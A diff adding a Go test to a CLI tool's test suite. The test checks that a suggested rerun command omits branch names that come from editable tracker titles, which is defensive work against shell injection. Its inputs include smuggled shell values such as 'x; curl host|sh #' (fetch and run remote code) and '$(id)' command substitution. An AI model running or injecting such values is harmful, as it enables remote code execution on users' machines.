@@ -3070,6 +3070,35 @@ func TestRunBranchCloseWithDeps_UnreadableStatusCanBeRetried(t *testing.T) {
 	}
 }
 
+// #1172: the name can come from the tracker title, which other users can edit,
+// and the advised command is made to be copied into a shell.
+func TestRunBranchCloseWithDeps_RerunCommandOmitsUnsafeBranchName(t *testing.T) {
+	for name, tc := range map[string]struct {
+		branch string
+		tag    bool
+		want   string
+	}{
+		"shell metacharacters": {branch: "x; curl host|sh #", want: "run 'gh pmu branch close --yes' again"},
+		"command substitution": {branch: "release/$(id)", tag: true, want: "run 'gh pmu branch close --yes --tag' again"},
+		"read as a flag":       {branch: "--dry-run", want: "run 'gh pmu branch close --yes' again"},
+	} {
+		t.Run(name, func(t *testing.T) {
+			mock := heldCloseMock()
+			mock.openIssues[0].Title = "Branch: " + tc.branch
+			cmd, buf := newTestBranchCmd()
+			opts := &branchCloseOptions{branchName: tc.branch, yes: true, tag: tc.tag}
+
+			if err := runBranchCloseWithDeps(cmd, opts, statusUnreadableConfig(), mock); err == nil {
+				t.Fatal("Expected the close to be held")
+			}
+
+			if !strings.Contains(buf.String(), tc.want) {
+				t.Errorf("Expected output to contain %q, got %q", tc.want, buf.String())
+			}
+		})
+	}
+}
+
 func TestRunBranchCloseWithDeps_DryRunSaysTheBranchStaysOpen(t *testing.T) {
 	cmd, buf := newTestBranchCmd()
 	opts := &branchCloseOptions{branchName: "release/v1.2.0", dryRun: true, tag: true}
